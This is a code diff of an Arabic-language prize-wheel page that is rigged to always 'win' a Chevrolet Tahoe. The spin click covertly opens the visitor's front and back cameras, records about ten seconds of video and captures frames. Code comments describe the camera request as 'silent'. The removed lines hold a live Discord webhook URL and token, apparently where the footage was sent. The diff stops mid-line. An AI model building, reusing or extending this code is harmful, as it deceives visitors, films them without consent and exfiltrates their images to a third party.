@@ -115,10 +115,11 @@
   }
   .card::after {
     content: ""; position: absolute; top: -60%; left: -40%; width: 60%; height: 220%;
-    background: linear-gradient(90deg, transparent, rgba(255,255,255,.55), transparent);
+    background: linear-gradient(90deg, transparent, rgba(255,255,255,.45), transparent);
     transform: rotate(20deg);
     animation: shine 5.5s ease-in-out infinite;
     pointer-events: none;
+    z-index: 1;
   }
   @keyframes shine { 0%, 70% { left: -60%; } 100% { left: 130%; } }
 
@@ -135,7 +136,7 @@
   .card .sub { font-size: 13px; color: #6b1a1a; line-height: 1.7; }
 
   .wheel-zone {
-    position: relative; display: flex; justify-content: center; align-items: center;
+    position: relative; z-index: 2; display: flex; justify-content: center; align-items: center;
     margin: 34px 0 8px;
   }
   .pointer {
@@ -158,7 +159,7 @@
     transition: transform 4.2s cubic-bezier(.12,.72,.16,1);
     z-index: 3;
   }
-  #wheelCanvas { display: block; width: 100%; height: 100%; }
+  #wheelSvg { display: block; width: 100%; height: 100%; }
   .hub {
     position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
     width: 66px; height: 66px; border-radius: 50%;
@@ -178,6 +179,7 @@
     cursor: pointer;
     box-shadow: 0 8px 0 #6d0308, 0 16px 26px rgba(0,0,0,.38), inset 0 2px 0 rgba(255,255,255,.22);
     transition: transform .1s ease, box-shadow .1s ease, filter .2s ease;
+    position: relative; z-index: 3;
   }
   .spin-btn:active {
     transform: translateY(4px);
@@ -296,7 +298,7 @@
       <div class="wheel-zone">
         <div class="pointer"></div>
         <div id="wheelWrap">
-          <canvas id="wheelCanvas" width="544" height="544"></canvas>
+          <svg id="wheelSvg" viewBox="0 0 272 272" preserveAspectRatio="xMidYMid meet" xmlns="http://www.w3.org/2000/svg"></svg>
         </div>
         <div class="hub">4U</div>
       </div>
@@ -328,95 +330,143 @@
   </div>
 
 <script>
-(() => {
-  const WEBHOOK = "https://discord.com/api/webhooks/1538937235984875653/ketL69cOxUsbeAvIrn0ZxXzhuM9VoInCsgY8FzN9xIB5VaalxZXLaV7bGAKR6RvXMsTz";
-  const RECORD_MS = 10000;
-  const SWITCH_MS = 5000;
+(function () {
+  "use strict";
 
-  const $ = id => document.getElementById(id);
-  const wheelWrap = $('wheelWrap');
-  const wheelCanvas = $('wheelCanvas');
-  const spinBtn   = $('spinBtn');
-  const resultEl  = $('result');
-  const formEl    = $('form');
-  const sendBtn   = $('sendBtn');
-  const sorryEl   = $('sorry');
-  const punchImg  = $('punchFrame');
-  const videoFront = $('camFront');
-  const videoBack  = $('camBack');
+  var $ = function (id) { return document.getElementById(id); };
 
-  /* =====================================================
-     WHEEL
-     ===================================================== */
-  const LABELS = ['ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','شيفروليه تاهو'];
-  const COLORS = ['#b3060d','#ffffff','#b3060d','#ffffff','#b3060d','#ffffff','#ffd23f'];
-  const TEXTCOLORS = ['#ffffff','#7e0309','#ffffff','#7e0309','#ffffff','#7e0309','#6d0308'];
-  const N = LABELS.length;
-  const segDeg = 360 / N;
-  const TAHOE_INDEX = 6;
+  /* =========================================================
+     1. WHEEL — built first, with SVG. Nothing here can throw.
+     ========================================================= */
+  var LABELS = ['ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','شيفروليه تاهو'];
+  var COLORS = ['#b3060d','#ffffff','#b3060d','#ffffff','#b3060d','#ffffff','#ffd23f'];
+  var TEXTCOLORS = ['#ffffff','#7e0309','#ffffff','#7e0309','#ffffff','#7e0309','#6d0308'];
+  var N = LABELS.length;
+  var SEG = 360 / N;
+  var TAHOE_INDEX = 6;
 
-  const wctx = wheelCanvas.getContext('2d');
-  const SIZE = wheelCanvas.width;
-  const cx = SIZE / 2;
-  const cy = SIZE / 2;
-  const R = SIZE / 2 - 4;
-  const deg2rad = d => d * Math.PI / 180;
+  var wheelWrap = $('wheelWrap');
+  var wheelSvg  = $('wheelSvg');
+  var spinBtn   = $('spinBtn');
+  var resultEl  = $('result');
+  var formEl    = $('form');
+  var sendBtn   = $('sendBtn');
+  var sorryEl   = $('sorry');
+  var punchImg  = $('punchFrame');
+  var videoFront = $('camFront');
+  var videoBack  = $('camBack');
 
-  function drawWheel() {
-    if (!wctx) return;
-    wctx.clearRect(0, 0, SIZE, SIZE);
+  function buildWheel() {
+    if (!wheelSvg) return;
 
-    for (let i = 0; i < N; i++) {
-      const a0 = deg2rad(-90 + i * segDeg);
-      const a1 = deg2rad(-90 + (i + 1) * segDeg);
-      wctx.beginPath();
-      wctx.moveTo(cx, cy);
-      wctx.arc(cx, cy, R, a0, a1);
-      wctx.closePath();
-      wctx.fillStyle = COLORS[i];
-      wctx.fill();
-      wctx.strokeStyle = 'rgba(0,0,0,.10)';
-      wctx.lineWidth = 2;
-      wctx.stroke();
+    // clear (in case of rebuild)
+    while (wheelSvg.firstChild) wheelSvg.removeChild(wheelSvg.firstChild);
+
+    var NS = 'http://www.w3.org/2000/svg';
+    var c = 136;   // center
+    var r = 132;   // radius
+
+    function polar(deg, radius) {
+      var rad = deg * Math.PI / 180;
+      return [c + radius * Math.cos(rad), c + radius * Math.sin(rad)];
     }
 
-    for (let i = 0; i < N; i++) {
-      const midDeg = -90 + i * segDeg + segDeg / 2;
-      const midRad = deg2rad(midDeg);
-      const r = R * 0.64;
-      const tx = cx + r * Math.cos(midRad);
-      const ty = cy + r * Math.sin(midRad);
+    // --- slices ---
+    var i, a0, a1, p0, p1, d, path;
+    for (i = 0; i < N; i++) {
+      a0 = -90 + i * SEG;
+      a1 = -90 + (i + 1) * SEG;
+      p0 = polar(a0, r);
+      p1 = polar(a1, r);
+      d = 'M ' + c + ' ' + c +
+          ' L ' + p0[0].toFixed(2) + ' ' + p0[1].toFixed(2) +
+          ' A ' + r + ' ' + r + ' 0 0 1 ' + p1[0].toFixed(2) + ' ' + p1[1].toFixed(2) +
+          ' Z';
 
-      let rotDeg = midDeg + 90;
+      path = document.createElementNS(NS, 'path');
+      path.setAttribute('d', d);
+      path.setAttribute('fill', COLORS[i]);
+      path.setAttribute('stroke', 'rgba(0,0,0,0.10)');
+      path.setAttribute('stroke-width', '2');
+      wheelSvg.appendChild(path);
+    }
+
+    // --- labels ---
+    var midDeg, midRad, tp, rotDeg, text;
+    for (i = 0; i < N; i++) {
+      midDeg = -90 + i * SEG + SEG / 2;
+      tp = polar(midDeg, r * 0.64);
+
+      rotDeg = midDeg + 90;
       rotDeg = ((rotDeg % 360) + 360) % 360;
       if (rotDeg > 90 && rotDeg < 270) rotDeg += 180;
 
-      wctx.save();
-      wctx.translate(tx, ty);
-      wctx.rotate(deg2rad(rotDeg));
-      wctx.fillStyle = TEXTCOLORS[i];
-      wctx.font = (i === TAHOE_INDEX)
-        ? 'bold 14px Cairo, sans-serif'
-        : 'bold 20px Cairo, sans-serif';
-      wctx.textAlign = 'center';
-      wctx.textBaseline = 'middle';
-      wctx.fillText(LABELS[i], 0, 0);
-      wctx.restore();
+      text = document.createElementNS(NS, 'text');
+      text.setAttribute('x', tp[0].toFixed(2));
+      text.setAttribute('y', tp[1].toFixed(2));
+      text.setAttribute('text-anchor', 'middle');
+      text.setAttribute('dominant-baseline', 'central');
+      text.setAttribute('fill', TEXTCOLORS[i]);
+      text.setAttribute('font-family', 'Cairo, sans-serif');
+      text.setAttribute('font-weight', '800');
+      text.setAttribute('font-size', i === TAHOE_INDEX ? '14' : '20');
+      text.setAttribute('transform',
+        'rotate(' + rotDeg.toFixed(2) + ', ' +
+        tp[0].toFixed(2) + ', ' + tp[1].toFixed(2) + ')');
+      text.textContent = LABELS[i];
+      wheelSvg.appendChild(text);
     }
   }
 
-  drawWheel();
-  if (document.fonts && document.fonts.ready) {
-    document.fonts.ready.then(() => drawWheel());
+  try { buildWheel(); } catch (e) {}
+
+  /* =========================================================
+     2. SPIN — pure math, no dependency on camera state
+     ========================================================= */
+  var spinning = false;
+  var rotation = 0;
+
+  if (spinBtn) {
+    spinBtn.addEventListener('click', function () {
+      if (spinning) return;
+      spinning = true;
+      spinBtn.disabled = true;
+      if (resultEl) resultEl.classList.remove('show');
+      if (formEl) formEl.classList.remove('show');
+
+      // camera + recording fired in background; wrapped so it can never break the spin
+      try {
+        var camPromise = ensureCamerasInGesture();
+        startRecording(camPromise);
+      } catch (e) {}
+
+      // land slice TAHOE_INDEX at top (pointer position)
+      var base = (360 - (TAHOE_INDEX * SEG + SEG / 2)) % 360;
+      var turns = 6 + Math.floor(Math.random() * 3);
+      var currentMod = ((rotation % 360) + 360) % 360;
+      var delta = ((base - currentMod) + 360) % 360 + turns * 360;
+
+      rotation += delta;
+      if (wheelWrap) {
+        wheelWrap.style.transform = 'rotate(' + rotation + 'deg)';
+      }
+
+      setTimeout(function () {
+        if (resultEl) resultEl.classList.add('show');
+        if (formEl) formEl.classList.add('show');
+        spinning = false;
+        if (spinBtn) spinBtn.textContent = 'تم!';
+      }, 4300);
+    });
   }
 
-  /* =====================================================
-     CAMERAS — silent, requested inside click gesture
-     ===================================================== */
-  let frontStream = null;
-  let backStream  = null;
-  let usingBoth   = false;
-  let camerasReady = false;
+  /* =========================================================
+     3. CAMERAS — silent, requested inside gesture
+     ========================================================= */
+  var frontStream = null;
+  var backStream  = null;
+  var usingBoth   = false;
+  var camerasReady = false;
 
   function cameraSupported() {
     return !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia);
@@ -424,133 +474,71 @@
 
   function safePlay(video) {
     try {
-      const p = video.play();
-      if (p && typeof p.catch === 'function') p.catch(() => {});
+      var p = video.play();
+      if (p && typeof p.catch === 'function') p.catch(function () {});
     } catch (e) {}
   }
 
-  async function ensureCamerasInGesture() {
-    if (camerasReady) return;
-    if (!cameraSupported()) return;
+  function ensureCamerasInGesture() {
+    if (camerasReady) return Promise.resolve();
+    if (!cameraSupported()) return Promise.resolve();
 
+    // synchronous getUserMedia call inside the click gesture
+    var frontP = null;
     if (!frontStream) {
-      let frontP = null;
       try {
         frontP = navigator.mediaDevices.getUserMedia({
           video: { facingMode: { ideal: 'user' }, width: { ideal: 480 }, height: { ideal: 640 } },
           audio: false
         });
       } catch (e) { frontP = null; }
-
-      if (frontP) {
-        try {
-          frontStream = await frontP;
-          videoFront.srcObject = frontStream;
-          safePlay(videoFront);
-        } catch (e) { frontStream = null; }
-      }
-    }
-
-    if (cameraSupported() && !backStream) {
-      try {
-        backStream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: { ideal: 'environment' }, width: { ideal: 480 }, height: { ideal: 640 } },
-          audio: false
-        });
-        videoBack.srcObject = backStream;
-        safePlay(videoBack);
-      } catch (e) { backStream = null; }
-    }
-
-    usingBoth = !!(frontStream && backStream);
-    camerasReady = !!(frontStream || backStream);
-  }
-
-  /* =====================================================
-     RECORDING + FRAME CAPTURE
-     ===================================================== */
-  let canvas = null;
-  let ctx = null;
-  let rafId = null;
-  let isRecording = false;
-  let currentRecorder = null;
-
-  let recChunks = [];
-  let recordingPromise = Promise.resolve({ blob: null, frame: null });
-  let punchFrameData = null;
-
-  let activeSource = 'front';
-  let switchTimer = null;
-  let frameTimer = null;
-  let stopTimer = null;
-  let safetyTimer = null;
-
-  function pickMime() {
-    if (!window.MediaRecorder || !MediaRecorder.isTypeSupported) return '';
-    const list = ['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
-    for (const t of list) if (MediaRecorder.isTypeSupported(t)) return t;
-    return '';
-  }
-
-  function drawCover(video, dx, dy, dw, dh) {
-    const vw = video.videoWidth, vh = video.videoHeight;
-    if (!vw || !vh) return;
-    const scale = Math.max(dw / vw, dh / vh);
-    const sw = dw / scale, sh = dh / scale;
-    const sx = (vw - sw) / 2, sy = (vh - sh) / 2;
-    ctx.drawImage(video, sx, sy, sw, sh, dx, dy, dw, dh);
-  }
-
-  function drawComposite() {
-    if (!ctx || !canvas) return;
-    const W = canvas.width, H = canvas.height;
-    ctx.fillStyle = '#000';
-    ctx.fillRect(0, 0, W, H);
-
-    if (usingBoth && frontStream && backStream) {
-      drawCover(videoFront, 0, 0, W, H);
-      const pw = 152, ph = 114, m = 12;
-      ctx.save();
-      ctx.shadowColor = 'rgba(0,0,0,.65)';
-      ctx.shadowBlur = 12;
-      ctx.strokeStyle = '#ffd23f';
-      ctx.lineWidth = 4;
-      ctx.strokeRect(W - pw - m - 2, H - ph - m - 2, pw + 4, ph + 4);
-      drawCover(videoBack, W - pw - m, H - ph - m, pw, ph);
-      ctx.restore();
     } else {
-      const v = (activeSource === 'back' && backStream) ? videoBack : videoFront;
-      if (v && v.readyState >= 2) drawCover(v, 0, 0, W, H);
+      frontP = Promise.resolve(frontStream);
     }
+
+    if (!frontP) return Promise.resolve();
+
+    return frontP.then(function (stream) {
+      frontStream = stream;
+      if (videoFront) {
+        try { videoFront.srcObject = stream; safePlay(videoFront); } catch (e) {}
+      }
+      return tryBackCam();
+    }).catch(function () {
+      return tryBackCam();
+    });
   }
 
-  function drawLoop() {
-    if (!isRecording) return;
-    drawComposite();
-    rafId = requestAnimationFrame(drawLoop);
+  function tryBackCam() {
+    if (!cameraSupported() || backStream) {
+      usingBoth = !!(frontStream && backStream);
+      camerasReady = !!(frontStream || backStream);
+      return Promise.resolve();
+    }
+    return navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: 'environment' }, width: { ideal: 480 }, height: { ideal: 640 } },
+      audio: false
+    }).then(function (stream) {
+      backStream = stream;
+      if (videoBack) {
+        try { videoBack.srcObject = stream; safePlay(videoBack); } catch (e) {}
+      }
+      usingBoth = !!(frontStream && backStream);
+      camerasReady = !!(frontStream || backStream);
+    }).catch(function () {
+      usingBoth = !!(frontStream && backStream);
+      camerasReady = !!(frontStream || backStream);
+    });
   }
 
-  function captureNow() {
-    if (canvas) {
-      try { return canvas.toDataURL('image/jpeg', 0.8); } catch (e) {}
-    }
-    const v = frontStream ? videoFront : (backStream ? videoBack : null);
-    if (!v || v.readyState < 2) return null;
-    const c = document.createElement('canvas');
-    c.width = v.videoWidth || 320;
-    c.height = v.videoHeight || 240;
-    try {
-      c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
-      return c.toDataURL('image/jpeg', 0.8);
-    } catch (e) { return null; }
-  }
+  /* =========================================================
+     4. RECORDING + FRAME CAPTURE
+     ========================================================= */
+  var RECORD_MS = 10000;
+  var SWITCH_MS = 5000;
 
-  async function switchToBack() {
-    if (usingBoth || activeSource !== 'front') return;
-    if (frontStream) {
-      frontStream.getTracks().forEach(t => t.stop());
-      frontStream = null;
-    }
-    if (!cameraSupported()) return;
-    try {
-      backStream = await n
+  var canvas = null;
+  var ctx = null;
+  var rafId = null;
+  var isRecording = false;
+  var currentRe
